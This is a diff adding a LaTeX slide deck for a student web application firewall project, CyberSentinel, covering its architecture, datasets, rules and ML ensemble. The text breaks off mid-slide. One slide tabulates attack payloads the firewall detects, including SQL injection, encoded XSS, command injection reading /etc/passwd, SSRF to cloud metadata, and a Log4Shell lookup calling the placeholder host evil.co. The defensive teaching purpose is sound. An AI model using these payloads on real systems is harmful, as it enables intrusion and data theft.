@@ -1,0 +1,776 @@
+\documentclass[aspectratio=169,10pt]{beamer}
+\usetheme{Warsaw}
+\usecolortheme{owl}
+
+% Required packages
+\usepackage{fontawesome5}
+\usepackage{tikz}
+\usepackage{pgf}
+\usepackage{pgffor}
+\usepackage{pgfmath}
+\usepackage{amsmath}
+\usepackage{graphicx}
+\usepackage{xcolor}
+\usepackage{booktabs}
+\usepackage{array}
+\graphicspath{{./}{./presentation/}{../docs/img/}{./docs/img/}{../evaluation/results/}{./evaluation/results/}}
+
+\usetikzlibrary{patterns,backgrounds,shapes.geometric,decorations.pathmorphing,calc,shadows,arrows.meta,positioning}
+
+% Custom colors for cybersecurity theme
+\definecolor{cyberdark}{RGB}{18,22,34}
+\definecolor{cybercard}{RGB}{26,33,54}
+\definecolor{cyberborder}{RGB}{45,62,102}
+\definecolor{cyberblue}{RGB}{0,191,255}
+\definecolor{cybergreen}{RGB}{53,208,186}
+\definecolor{cyberlime}{RGB}{50,205,50}
+\definecolor{cyberred}{RGB}{255,92,122}
+\definecolor{cyberwarn}{RGB}{255,184,77}
+\definecolor{cybermuted}{RGB}{165,180,220}
+
+% Background and theme settings
+\setbeamercolor{background canvas}{bg=cyberdark}
+\setbeamercolor{title}{fg=cyberblue}
+\setbeamercolor{frametitle}{fg=cyberblue,bg=cybercard}
+\setbeamercolor{normal text}{fg=white}
+\setbeamercolor{itemize item}{fg=cybergreen}
+\setbeamercolor{itemize subitem}{fg=cyberblue}
+\setbeamercolor{block title}{fg=cyberblue,bg=cybercard}
+\setbeamercolor{block body}{fg=white,bg=cybercard}
+\setbeamertemplate{navigation symbols}{}
+
+% Clean footer template
+\setbeamertemplate{footline}{%
+    \begin{beamercolorbox}[wd=\paperwidth,ht=2.6ex,dp=1.1ex,leftskip=.4cm,rightskip=.4cm]{structure}%
+        \scriptsize\textcolor{cyberblue}{\faGithub\ faisaliqbalkhattak \quad|\quad CyberSentinel WAF v2.0}%
+        \hfill%
+        \textcolor{cybermuted}{SEECS -- NUST \quad [\insertframenumber/\inserttotalframenumber]}%
+    \end{beamercolorbox}%
+}
+
+% Custom TikZ styles
+\tikzset{
+    binary/.style={font=\tiny\ttfamily},
+    cyber node/.style={draw=cyberblue,thick,fill=cyberdark,opacity=0.25},
+    cyber line/.style={cyberblue,thick,opacity=0.18},
+    math line/.style={cyberlime,thick,opacity=0.12},
+    archbox/.style={
+        draw=cyberblue,
+        fill=cybercard,
+        rounded corners=5pt,
+        thick,
+        text=white,
+        align=center,
+        font=\scriptsize\bfseries,
+        minimum height=0.95cm,
+        inner sep=4pt
+    },
+    archarrow/.style={-{Stealth[length=2.2mm]},line width=1.1pt,draw=cybergreen}
+}
+
+% Reusable subtle binary & network background macro + sleek footer bar
+\newcommand{\cyberbg}{%
+    \begin{tikzpicture}[remember picture,overlay]
+        \fill[cyberdark] (current page.south west) rectangle (current page.north east);
+        \foreach \i in {0,...,32} {
+            \foreach \j in {0,...,16} {
+                \node[binary,text=cyberlime,opacity=0.07]
+                at ([xshift=\i*0.52cm,yshift=-\j*0.58cm]current page.north west) {%
+                    \pgfmathrandominteger{\result}{0}{1}\result%
+                };
+            }
+        }
+        \foreach \col in {-5.5,0,5.5} {
+            \foreach \row in {-2.5,2.2} {
+                \foreach \radius in {0.4,0.8} {
+                    \foreach \angle in {0,45,...,315} {
+                        \node[binary,text=cyberblue,opacity=0.10]
+                        at ([xshift=\col cm + \radius*cos(\angle)*1cm,yshift=\row cm + \radius*sin(\angle)*1cm]current page.center) {%
+                            \pgfmathrandominteger{\result}{0}{1}\result%
+                        };
+                    }
+                }
+            }
+        }
+        \begin{scope}[shift={(current page.center)},opacity=0.09]
+            \foreach \i in {-2,...,2} {
+                \foreach \j in {-1,...,1} {
+                    \node[cyber node,circle,minimum size=0.38cm] at ({\i*3.2},{\j*2.4}) {};
+                    \ifnum\j<1
+                        \ifnum\i<2
+                            \draw[math line] ({\i*3.2},{\j*2.4}) -- ({(\i+1)*3.2},{(\j+1)*2.4});
+                        \fi
+                    \fi
+                }
+            }
+        \end{scope}
+        % Sleek bottom footer bar
+        \fill[cybercard,opacity=0.92] (current page.south west) rectangle ([yshift=0.46cm]current page.south east);
+        \draw[cyberborder,line width=0.5pt] ([yshift=0.46cm]current page.south west) -- ([yshift=0.46cm]current page.south east);
+        \node[anchor=west,font=\tiny,text=cyberblue] at ([xshift=0.4cm,yshift=0.23cm]current page.south west) {\faGithub\ faisaliqbalkhattak \quad|\quad CyberSentinel WAF v2.0};
+        \node[anchor=east,font=\tiny,text=cybermuted] at ([xshift=-0.4cm,yshift=0.23cm]current page.south east) {SEECS -- NUST \quad [\insertframenumber/\inserttotalframenumber]};
+    \end{tikzpicture}%
+}
+
+% Styled card helper
+\newcommand{\cyberpanel}[3][0.90\linewidth]{%
+    \begin{tikzpicture}
+        \node[draw=cyberborder,fill=cybercard,fill opacity=0.92,text opacity=1,rounded corners=6pt,thick,inner sep=6.5pt,text width=#1] {%
+            {\color{cyberblue}\textbf{#2}}\\[3pt]
+            {\color{white}#3}%
+        };
+    \end{tikzpicture}%
+}
+
+\begin{document}
+
+% ============================================================================
+% SLIDE 1: Title Page
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \begin{center}
+        \vspace{0.9cm}
+        {\footnotesize\textcolor{cybergreen}{\faIcon{shield-alt}\ \textbf{HYBRID REVERSE-PROXY WEB APPLICATION FIREWALL}}}\\[0.3cm]
+        {\Huge\textbf{\textcolor{white}{CyberSentinel} \textcolor{cyberblue}{WAF}}}\\[0.25cm]
+        {\Large\textcolor{cybergreen}{151 Evasion-Aware Signature Rules + 3-Model ML Ensemble}}\\[0.2cm]
+        {\normalsize\textcolor{cybermuted}{Real-Time Threat Blocking, Explainable Verdicts \& Interactive Attack Lab (\textasciitilde 3.2 ms Latency)}}\\[0.65cm]
+
+        \begin{tikzpicture}
+            \foreach \x/\val/\lbl in {-4.8/151 Rules/19 Attack Categories, -1.6/3.2 ms/p50 CPU Inspection, 1.6/100\%/Live Exploit Prevention, 4.8/0.00\%/Blind Hold-Out FPR} {
+                \node[draw=cyberblue,fill=cybercard,rounded corners=5pt,minimum width=2.85cm,minimum height=1.15cm,align=center] at (\x,0) {%
+                    {\large\textbf{\textcolor{cybergreen}{\val}}}\\[-1pt]
+                    {\tiny\textcolor{white}{\lbl}}
+                };
+            }
+        \end{tikzpicture}
+
+        \vspace{0.75cm}
+        {\normalsize Presented by \textbf{\textcolor{cyberblue}{Faisal Iqbal}} \textcolor{cybermuted}{(BESE-14)}}\\[0.1cm]
+        {\footnotesize\textcolor{cybermuted}{School of Electrical Engineering and Computer Science (SEECS) --- NUST}}
+    \end{center}
+\end{frame}
+
+% ============================================================================
+% SLIDE 2: Agenda
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.25cm}
+    {\LARGE\textbf{\textcolor{cyberblue}{\faIcon{list-ul}\ \ Presentation Agenda}}}\\[0.35cm]
+    \begin{columns}[T,onlytextwidth]
+        \begin{column}{0.48\textwidth}
+            \cyberpanel{\faIcon{user-shield}\ Foundations \& Architecture}{
+                \small
+                \begin{itemize}\setlength\itemsep{4pt}
+                    \item[\textcolor{cybergreen}{01}] About the Developer \& Project Milestones
+                    \item[\textcolor{cybergreen}{02}] Problem Statement \& Solution Overview
+                    \item[\textcolor{cybergreen}{03}] WAF Market Value \& Business Opportunity
+                    \item[\textcolor{cybergreen}{04}] Transparent Reverse-Proxy Architecture
+                    \item[\textcolor{cybergreen}{05}] Datasets \& Multi-Tier Evaluation Corpora
+                    \item[\textcolor{cybergreen}{06}] Multi-Layer Decoding \& Evasion Defense
+                \end{itemize}
+            }
+        \end{column}
+        \begin{column}{0.48\textwidth}
+            \cyberpanel{\faBrain\ Hybrid Engine, UI \& Evaluation}{
+                \small
+                \begin{itemize}\setlength\itemsep{4pt}
+                    \item[\textcolor{cyberblue}{07}] 151 Signature Rules Across 19 Categories
+                    \item[\textcolor{cyberblue}{08}] Dual Feature Extraction (Text + 82 Numeric)
+                    \item[\textcolor{cyberblue}{09}] 3-Model ML Ensemble \& 0.3 ms Fast Inference
+                    \item[\textcolor{cyberblue}{10}] Hybrid Score Fusion, Modes \& Self-Protection
+                    \item[\textcolor{cyberblue}{11}] Live Dashboard, Attack Lab \& Vulnerable Shop
+                    \item[\textcolor{cyberblue}{12}] Verified Benchmarks, Docker Stack \& Future Work
+                \end{itemize}
+            }
+        \end{column}
+    \end{columns}
+\end{frame}
+
+% ============================================================================
+% SLIDE 3: About Me
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.05cm}
+    {\Large\textbf{\textcolor{cyberblue}{\faIcon{id-badge}\ \ About the Developer}}}\\[0.22cm]
+    \begin{columns}[c,onlytextwidth]
+        \begin{column}{0.66\textwidth}
+            \cyberpanel{Faisal Iqbal (BESE-14)}{
+                \footnotesize
+                \begin{itemize}\setlength\itemsep{3pt}
+                    \item \textbf{Program:} B.E. Software Engineering, SEECS --- NUST
+                    \item \textbf{Focus:} Information Security, Applied Machine Learning \& Systems Engineering
+                    \item \textbf{Project Journey:} Evolved CyberSentinel from an initial ML concept into a complete, production-structured \textbf{Hybrid Reverse-Proxy WAF (v2.0)}
+                \end{itemize}
+            }
+            \vspace{0.18cm}
+            \cyberpanel{Delivered Engineering Artifacts}{
+                \scriptsize
+                \textcolor{cybergreen}{$\checkmark$} \textbf{12-module Python WAF package} (\texttt{waf/}) + CLI (\texttt{train | serve | demo | up | eval | check})\\[2pt]
+                \textcolor{cybergreen}{$\checkmark$} \textbf{Deliberately vulnerable target app} (\texttt{demo\_app/}) for real end-to-end exploit verification\\[2pt]
+                \textcolor{cybergreen}{$\checkmark$} \textbf{105 automated pytest tests} + \textbf{5-part reproducible benchmark suite} (\texttt{evaluation/})
+            }
+        \end{column}
+        \begin{column}{0.29\textwidth}
+            \centering
+            \begin{tikzpicture}
+                \node[draw=cyberblue,line width=1.4pt,rounded corners=6pt,inner sep=3pt,fill=cybercard] {%
+                    \includegraphics[width=0.86\textwidth,height=4.4cm,keepaspectratio]{mypic.jpeg}%
+                };
+            \end{tikzpicture}
+        \end{column}
+    \end{columns}
+    \vspace{0.25cm}
+\end{frame}
+
+% ============================================================================
+% SLIDE 4: Problem Statement & Completed Project Overview
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.2cm}
+    {\LARGE\textbf{\textcolor{cyberblue}{\faBullseye\ \ Problem Statement \& Project Status}}}\\[0.25cm]
+    \begin{columns}[T,onlytextwidth]
+        \begin{column}{0.48\textwidth}
+            \cyberpanel{Why Traditional WAFs Struggle}{
+                \footnotesize
+                \begin{itemize}\setlength\itemsep{4pt}
+                    \item \textbf{Payload Evasion:} Double URL/HTML encoding, SQL comments (\texttt{UN/**/ION}), null bytes \& case mixing bypass naive regexes.
+                    \item \textbf{Unknown / Tampered Requests:} Signature rules are blind to malformed zero-day anomalies (\textit{e.g.}, CSIC anomalous traffic achieves only 20.9\% recall with rules alone).
+                    \item \textbf{False Positives:} Over-broad rules block real users (\textit{e.g.}, \texttt{O'Brien} or \textit{``select a size from the list''}).
+                \end{itemize}
+            }
+        \end{column}
+        \begin{column}{0.48\textwidth}
+            \cyberpanel{Completed Implementation Status (100\%)}{
+                \footnotesize
+                \begin{itemize}\setlength\itemsep{3.5pt}
+                    \item[\textcolor{cybergreen}{$\checkmark$}] \textbf{Transparent Reverse Proxy:} FastAPI + \texttt{httpx} gateway (\texttt{:8000}) protecting upstream apps (\texttt{:9000})
+                    \item[\textcolor{cybergreen}{$\checkmark$}] \textbf{151 Evasion-Aware Rules:} 19 threat categories across 4 normalized views
+                    \item[\textcolor{cybergreen}{$\checkmark$}] \textbf{3-Model ML Ensemble:} TF-IDF + LR, HistGradientBoosting (82 features) \& IsolationForest
+                    \item[\textcolor{cybergreen}{$\checkmark$}] \textbf{0.3 ms Fast Tree Inference:} Pure-Python tree compiler (\texttt{fastinfer.py}), no GPU required
+                    \item[\textcolor{cybergreen}{$\checkmark$}] \textbf{Live Dashboard \& Attack Lab:} Zero-CDN UI at \texttt{/\_\_waf/} + 105 passing tests
+                \end{itemize}
+            }
+        \end{column}
+    \end{columns}
+\end{frame}
+
+% ============================================================================
+% SLIDE 5: WAF Market Value & Business Opportunity
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.2cm}
+    {\LARGE\textbf{\textcolor{cyberblue}{\faIcon{chart-line}\ \ WAF Market Value \& Business Opportunity}}}\\[0.25cm]
+    \begin{columns}[c,onlytextwidth]
+        \begin{column}{0.60\textwidth}
+            \cyberpanel{Commercial Relevance \& Competitive Edge}{
+                \footnotesize
+                \begin{itemize}\setlength\itemsep{5pt}
+                    \item \textbf{Global Market Growth:} Valued at \textbf{\$7.33B in 2024}, projected to reach \textbf{\$25.78B by 2032} (\textbf{17.0\% CAGR}).
+                    \item \textbf{Local Enterprise Demand:} Licensing opportunity for Pakistani fintech, banking, e-commerce, and government portals.
+                    \item \textbf{Zero-GPU Cost Advantage:} Eliminates expensive GPU servers---full hybrid ML inspection runs in \textbf{3.2 ms on standard CPUs}.
+                    \item \textbf{Explainable Security:} Every block cites exact matched rule weights, ML probabilities, and human-readable reasons.
+                    \item \textbf{Safe Rollout:} Live \textbf{Monitor Mode} \& 3 sensitivity levels let teams audit traffic with zero downtime before enforcing blocks.
+                \end{itemize}
+            }
+        \end{column}
+        \begin{column}{0.36\textwidth}
+            \centering
+            \begin{tikzpicture}[scale=0.82]
+                \fill[cybercard,rounded corners=6pt] (-0.8,-1.3) rectangle (4.4,5.6);
+                \draw[cyberborder,thick,rounded corners=6pt] (-0.8,-1.3) rectangle (4.4,5.6);
+                \draw[white,thick] (0,0) -- (3.8,0) -- (3.8,4.8) -- (0,4.8) -- cycle;
+                \node[white,left,font=\scriptsize] at (0,0) {0};
+                \node[white,left,font=\scriptsize] at (0,0.96) {5B};
+                \node[white,left,font=\scriptsize] at (0,1.92) {10B};
+                \node[white,left,font=\scriptsize] at (0,2.88) {15B};
+                \node[white,left,font=\scriptsize] at (0,3.84) {20B};
+                \node[white,left,font=\scriptsize] at (0,4.8) {25B};
+                \foreach \y in {0.96,1.92,2.88,3.84} {
+                    \draw[white,opacity=0.2] (0,\y) -- (3.8,\y);
+                }
+                \shade[top color=cyberblue,bottom color=cyberblue!35] (0.35,0) rectangle (1.15,1.41);
+                \shade[top color=cyberblue,bottom color=cyberblue!35] (1.50,0) rectangle (2.30,2.88);
+                \shade[top color=cybergreen,bottom color=cyberblue!45] (2.65,0) rectangle (3.45,4.95);
+                \node[white,font=\scriptsize\bfseries] at (0.75,1.68) {\$7.33B};
+                \node[white,font=\scriptsize\bfseries] at (1.90,3.15) {\$15.0B};
+                \node[cybergreen,font=\scriptsize\bfseries] at (3.05,5.22) {\$25.78B};
+                \node[white,font=\scriptsize] at (0.75,-0.35) {2024};
+                \node[white,font=\scriptsize] at (1.90,-0.35) {2028};
+                \node[white,font=\scriptsize] at (3.05,-0.35) {2032};
+                \node[cyberblue,font=\scriptsize\bfseries] at (1.9,-0.88) {Global WAF Market (USD)};
+            \end{tikzpicture}
+        \end{column}
+    \end{columns}
+\end{frame}
+
+% ============================================================================
+% SLIDE 6: End-to-End System Architecture
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.05cm}
+    {\Large\textbf{\textcolor{cyberblue}{\faIcon{project-diagram}\ \ System Architecture --- Reverse-Proxy Pipeline}}}\\[0.15cm]
+    \begin{center}
+        \begin{tikzpicture}[scale=0.88,transform shape]
+            \node[archbox,minimum width=2.0cm] (client) at (0,2.0) {\faGlobe\ Client /\\Attacker};
+            \node[archbox,minimum width=2.3cm] (gw) at (2.8,2.0) {\faServer\ FastAPI Gateway\\{\tiny Rate Limit + Size Guard}};
+            \node[archbox,minimum width=2.5cm] (dec) at (5.9,2.0) {\faCode\ Field Parser\\{\tiny 4-Layer Decode (4 Views)}};
+            \node[archbox,minimum width=2.5cm,draw=cyberwarn] (rules) at (9.2,2.75) {\faIcon{shield-alt}\ 151 Rules\\{\tiny 19 Cats (Noisy-OR)}};
+            \node[archbox,minimum width=2.5cm,draw=cybergreen] (ml) at (9.2,1.25) {\faBrain\ 3-Model ML\\{\tiny LR + HGB + IsoForest}};
+            \node[archbox,minimum width=2.3cm] (fuse) at (12.3,2.0) {\faIcon{balance-scale}\ Score Fusion\\{\tiny Paranoia 1 / 2 / 3}};
+
+            \node[archbox,minimum width=2.5cm,draw=cyberred] (block) at (12.3,-0.15) {\faBan\ HTTP 403 Page\\{\tiny Ref ID + Category}};
+            \node[archbox,minimum width=2.7cm,draw=cybergreen] (up) at (8.7,-0.15) {\faIcon{shopping-bag}\ Protected App\\{\tiny Upstream (:9000) via httpx}};
+            \node[archbox,minimum width=3.5cm,draw=cyberblue] (store) at (4.3,-0.15) {\faIcon{tachometer-alt}\ EventStore \& Dashboard\\{\tiny Ring Buffer + events.jsonl + /\_\_waf/}};
+
+            \draw[archarrow] (client) -- (gw);
+            \draw[archarrow] (gw) -- (dec);
+            \draw[archarrow] (dec.east) -- ++(0.25,0) |- (rules.west);
+            \draw[archarrow] (dec.east) -- ++(0.25,0) |- (ml.west);
+            \draw[archarrow,draw=cyberwarn] (rules.south) -- node[right,font=\tiny,text=cyberwarn]{22 rule feats} (ml.north);
+            \draw[archarrow] (rules.east) -| (fuse.north);
+            \draw[archarrow] (ml.east) -| (fuse.south);
+            \draw[archarrow,draw=cyberred] (fuse.south) -- node[right,font=\tiny,text=cyberred]{block} (block.north);
+            \draw[archarrow,draw=cybergreen] (fuse.south west) -- node[above,sloped,font=\tiny,text=cybergreen]{allow / monitor} (up.north east);
+            \draw[archarrow,draw=cyberblue,dashed] (fuse.south west) .. controls +(0,-0.9) and +(1.5,0.7) .. (store.north east);
+        \end{tikzpicture}
+    \end{center}
+    \vspace{-0.1cm}
+    \cyberpanel[0.94\textwidth]{Data Plane vs. Control Plane Separation (\texttt{waf/api.py})}{
+        \scriptsize
+        \textbf{Data Plane (\texttt{/*}):} Preserves raw path, query bytes \& repeated \texttt{Set-Cookie} headers; executes regex/ML + synchronous \texttt{httpx} forwarding in worker threads (\textasciitilde 5$\times$ faster than async event-loop proxying on Windows).\quad
+        \textbf{Control Plane (\texttt{/\_\_waf/*}):} Live Dashboard, OpenAPI Docs, dry-run \texttt{/api/inspect}, live mode/paranoia config, and statistics API.
+    }
+\end{frame}
+
+% ============================================================================
+% SLIDE 7: Datasets & Multi-Tier Corpora
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.2cm}
+    {\LARGE\textbf{\textcolor{cyberblue}{\faDatabase\ \ Datasets \& Evaluation Corpora}}}\\[0.25cm]
+    \begin{columns}[T,onlytextwidth]
+        \begin{column}{0.48\textwidth}
+            \cyberpanel{Model Training Data (65,732 Requests)}{
+                \footnotesize
+                \begin{itemize}\setlength\itemsep{4pt}
+                    \item \textbf{CSIC-2010 HTTP Dataset:} Public benchmark of real HTTP traffic (\textbf{36,000 valid} + \textbf{25,065 anomalous} requests). Strictly partitioned so hold-out test data (\textbf{48,533 reqs}) is \textit{never} seen during training.
+                    \item \textbf{Synthetic Benign Generator (\texttt{waf/synth.py}):} Generates \textbf{17,200 diverse benign requests} (REST JSON, search queries, apostrophes like \texttt{O'Brien}, prose with SQL words, parameterless static paths) so ML learns general web traffic instead of memorizing one Spanish shop.
+                \end{itemize}
+            }
+        \end{column}
+        \begin{column}{0.48\textwidth}
+            \cyberpanel{Multi-Tier Validation Benchmarks}{
+                \footnotesize
+                \begin{itemize}\setlength\itemsep{4pt}
+                    \item \textbf{Self-Made Corpus (3,046 reqs):} \textbf{968 attacks} (\textit{classic}, \textit{evasive}, \textit{novel}) across 18+ families + \textbf{2,078 benign} requests including \textbf{98 ``hard negatives''} (code snippets, SQL keywords in prose).
+                    \item \textbf{Frozen Blind Hold-Out (270 reqs):} \textbf{156 unseen attacks} + \textbf{114 benign} requests written \textit{after} freezing rules \& models---unbiased generalization metric.
+                    \item \textbf{Live HTTP Target (\texttt{ShopDemo}):} \textbf{3,316 real HTTP requests} replayed directly and through the WAF.
+                \end{itemize}
+            }
+        \end{column}
+    \end{columns}
+\end{frame}
+
+% ============================================================================
+% SLIDE 8: Request Normalisation & Evasion Defense
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.2cm}
+    {\LARGE\textbf{\textcolor{cyberblue}{\faIcon{unlock-alt}\ \ Multi-Layer Decoding \& Evasion Defense}}}\\[0.25cm]
+    \begin{columns}[T,onlytextwidth]
+        \begin{column}{0.50\textwidth}
+            \cyberpanel{Complete Input Extraction (\texttt{waf/request.py})}{
+                \footnotesize
+                Every client-controlled surface is extracted and capped safely (16 KB/field, 256 KB body):
+                \begin{itemize}\setlength\itemsep{3pt}
+                    \item \textbf{URL Path \& Query:} Raw path segments + key/value parameters
+                    \item \textbf{Structured Bodies:} URL-encoded forms, nested JSON keys/values, XML text \& raw payloads
+                    \item \textbf{Selected Headers:} \texttt{User-Agent}, \texttt{Referer}, \texttt{Cookie}, and custom \texttt{X-*} headers (catches Log4Shell \& Shellshock!)
+                \end{itemize}
+            }
+        \end{column}
+        \begin{column}{0.46\textwidth}
+            \cyberpanel{4-Layer Decoding \& 4 Matching Views}{
+                \footnotesize
+                Iterative decoding (up to \textbf{4 layers}) strips URL \texttt{\%XX}, HTML entities, \texttt{\textbackslash uXXXX} / \texttt{\%uXXXX}, and null bytes (\texttt{\%00}):
+                \begin{itemize}\setlength\itemsep{3pt}
+                    \item \textbf{\texttt{r} (Raw):} Case-sensitive raw bytes (catches overlong UTF-8 \& triple-encoding \texttt{\%25...})
+                    \item \textbf{\texttt{d} (Decoded):} Preserves newlines for CRLF / header injection checks
+                    \item \textbf{\texttt{c} (Canonical):} Lower-cased, SQL comments $\rightarrow$ space, whitespace collapsed
+                    \item \textbf{\texttt{n} (No-Comment):} Inline comments deleted (\texttt{UN/**/ION} $\rightarrow$ \texttt{union})
+                \end{itemize}
+            }
+        \end{column}
+    \end{columns}
+\end{frame}
+
+% ============================================================================
+% SLIDE 9: Signature Engine - 151 Rules Across 19 Categories
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.05cm}
+    {\Large\textbf{\textcolor{cyberblue}{\faIcon{shield-alt}\ \ Signature Engine --- 151 Rules Across 19 Categories}}}\\[0.2cm]
+    \begin{columns}[T,onlytextwidth]
+        \begin{column}{0.32\textwidth}
+            \cyberpanel{Injection Families}{
+                \scriptsize
+                \begin{itemize}\setlength\itemsep{2.5pt}
+                    \item \textbf{SQL Injection (SQLi)}
+                    \item \textbf{NoSQL Injection} (\texttt{\$ne}, \texttt{\$where})
+                    \item \textbf{OS Command Injection}
+                    \item \textbf{Code Injection / RCE}
+                    \item \textbf{Template Injection (SSTI)}
+                    \item \textbf{LDAP / XPath Injection}
+                    \item \textbf{CRLF / Header Injection}
+                \end{itemize}
+            }
+        \end{column}
+        \begin{column}{0.32\textwidth}
+            \cyberpanel{Web, File \& XML/SSRF}{
+                \scriptsize
+                \begin{itemize}\setlength\itemsep{2.5pt}
+                    \item \textbf{Cross-Site Scripting (XSS)}
+                    \item \textbf{Path Traversal / LFI}
+                    \item \textbf{Server-Side Include (SSI)}
+                    \item \textbf{Server-Side Request Forgery}
+                    \item \textbf{XML External Entity (XXE)}
+                    \item \textbf{Insecure Deserialization}
+                    \item \textbf{Prototype Pollution}
+                \end{itemize}
+            }
+        \end{column}
+        \begin{column}{0.32\textwidth}
+            \cyberpanel{Exploits, Recon \& Scoring}{
+                \scriptsize
+                \begin{itemize}\setlength\itemsep{2.5pt}
+                    \item \textbf{Log4Shell / OGNL / Shellshock}
+                    \item \textbf{Attack Tools \& Scanners}
+                    \item \textbf{Buffer Overflow / Format Str}
+                    \item \textbf{Recon / Info Disclosure}
+                    \item \textbf{Protocol Violations}
+                \end{itemize}
+                \vspace{3pt}
+                \textcolor{cybergreen}{\textbf{Noisy-OR Aggregation:}}\\
+                $s_{\text{rule}} = 1 - \prod_{i}(1 - w_i)$\\
+                {\tiny Fast pre-filter: \textasciitilde 0.4 ms on clean traffic}
+            }
+        \end{column}
+    \end{columns}
+\end{frame}
+
+% ============================================================================
+% SLIDE 10: Concrete Attack Payloads & Prevention
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.05cm}
+    {\Large\textbf{\textcolor{cyberblue}{\faBug\ \ Attack Payloads \& Evasion Techniques Blocked}}}\\[0.18cm]
+    \centering
+    \scriptsize
+    \renewcommand{\arraystretch}{1.22}
+    \begin{tabular}{>{\bfseries\color{cybergreen}}p{2.75cm} >{\ttfamily\scriptsize\color{white}}p{5.55cm} >{\scriptsize\color{cybermuted}}p{4.65cm}}
+        \toprule
+        \textcolor{cyberblue}{Attack Category} & \textcolor{cyberblue}{\textrm{\textbf{Representative Malicious Payload}}} & \textcolor{cyberblue}{\textbf{How CyberSentinel Detects It}} \\
+        \midrule
+        SQLi + Comment Evasion & 1 UN/**/ION SEL/**/ECT user,pass-- & Comment-stripped view (\texttt{n}) reconstructs \texttt{union select} (\texttt{w=0.95}) + ML n-grams \\
+        Double-Encoded XSS & \%253Cscript\%253Ealert(1)\%253C/script\%253E & 2-layer URL decode unveils \texttt{<script>} (\texttt{xss-script-tag}, \texttt{w=0.96}) \\
+        OS Command Injection & /ping?host=127.0.0.1;cat /etc/passwd & Shell separator + command rule (\texttt{w=0.88}) + sensitive path rule (\texttt{w=0.88}) \\
+        SSRF Cloud Metadata & /fetch?url=http://169.254.169.254/latest/ & Blocks cloud IMDS IPs, loopback/RFC1918 targets \& dangerous schemes (\texttt{w=0.95}) \\
+        Log4Shell (Header) & User-Agent: \$\{jndi:ldap://evil.co/exp\} & Header extraction + de-obfuscated JNDI lookup signature (\texttt{w=0.99}) \\
+        NoSQL JSON Operator & \{"user":"admin","pass":\{"\$ne":null\}\} & Recursive JSON key extraction catches MongoDB \texttt{\$ne}/\texttt{\$gt}/\texttt{\$regex} (\texttt{w=0.92}) \\
+        XXE \& SSTI & <!ENTITY x SYSTEM "file:///etc/passwd"> & DOCTYPE ENTITY rule (\texttt{w=0.96}) \& Jinja/EL template expression rules \\
+        \bottomrule
+    \end{tabular}
+    \vspace{0.25cm}
+\end{frame}
+
+% ============================================================================
+% SLIDE 11: Feature Extraction (Text View + 82 Numeric Features)
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.05cm}
+    {\Large\textbf{\textcolor{cyberblue}{\faIcon{sliders-h}\ \ Feature Engineering --- Text View + 82 Numeric Features}}}\\[0.18cm]
+    \begin{columns}[T,onlytextwidth]
+        \begin{column}{0.48\textwidth}
+            \cyberpanel{1. Site-Agnostic Text View (\texttt{ml\_text})}{
+                \scriptsize
+                \begin{itemize}\setlength\itemsep{2.5pt}
+                    \item Feeds \textbf{TF-IDF Character 2--5-grams} (up to \textbf{250,000 n-gram features}, sublinear TF).
+                    \item Replaces literal URL paths with structural \textbf{\texttt{path\_shape}} (\textit{e.g.}, \texttt{/tienda1/publico/entrar.jsp} $\rightarrow$ \texttt{/seg/seg/seg.ext}) so ML never overfits site-specific filenames.
+                \end{itemize}
+            }
+            \vspace{0.14cm}
+            \cyberpanel{2. Rule Evidence Vector (22 Features)}{
+                \scriptsize
+                Total noisy-OR \texttt{rule\_score}, \texttt{rule\_count}, \texttt{rule\_max} weight + \textbf{19 per-category scores}---teaching Gradient Boosting which weak rules are trustworthy in context.
+            }
+        \end{column}
+        \begin{column}{0.48\textwidth}
+            \cyberpanel{3. Lexical Statistical Vector (60 Features)}{
+                \scriptsize
+                \begin{itemize}\setlength\itemsep{2.5pt}
+                    \item \textbf{Structure \& Size:} Total/max/mean field lengths, param count, path depth, query/body length, GET/POST flags
+                    \item \textbf{Information Theory:} Character \textbf{Shannon entropy} \& \textbf{bigram entropy}, max repeated-char run
+                    \item \textbf{Ratios \& Encoding:} Alpha, digit, uppercase, whitespace, special \& non-ASCII ratios; decode layers; null-byte flag
+                    \item \textbf{Lexical Signals:} \texttt{../} \& \texttt{\%} counts, SQL/XSS/Cmd keyword hits + \textbf{31 individual special-char counts}
+                    \item \textcolor{cyberwarn}{\textbf{Live-Test Fix:}} Header counts excluded from ML after live browser testing revealed a 12\% FP artifact!
+                \end{itemize}
+            }
+        \end{column}
+    \end{columns}
+    \vspace{0.25cm}
+\end{frame}
+
+% ============================================================================
+% SLIDE 12: 3-Model ML Ensemble & 0.3 ms Fast Inference
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.05cm}
+    {\Large\textbf{\textcolor{cyberblue}{\faBrain\ \ 3-Model ML Ensemble \& 0.3 ms Fast Tree Inference}}}\\[0.18cm]
+    \begin{columns}[T,onlytextwidth]
+        \begin{column}{0.61\textwidth}
+            \cyberpanel{Complementary 3-Model Ensemble (\texttt{waf/ml.py})}{
+                \footnotesize
+                \begin{enumerate}\setlength\itemsep{4.5pt}
+                    \item \textbf{Char 2--5-gram TF-IDF + Logistic Regression ($w = 0.45$):}\\
+                    Captures fine-grained sub-word syntax \& obfuscated payload tokens (\textbf{ROC-AUC 0.9690} on CSIC hold-out).
+                    \item \textbf{HistGradientBoostingClassifier ($w = 0.45$):}\\
+                    250 shallow trees over the \textbf{82 numeric features} (60 lexical + 22 rule scores) (\textbf{ROC-AUC 0.9796}).
+                    \item \textbf{IsolationForest Novelty Detector ($w = 0.10$):}\\
+                    200 trees trained \textbf{exclusively on benign traffic} (60 lexical features); flags statistical outliers above the 97th benign percentile.
+                \end{enumerate}
+                \vspace{2pt}
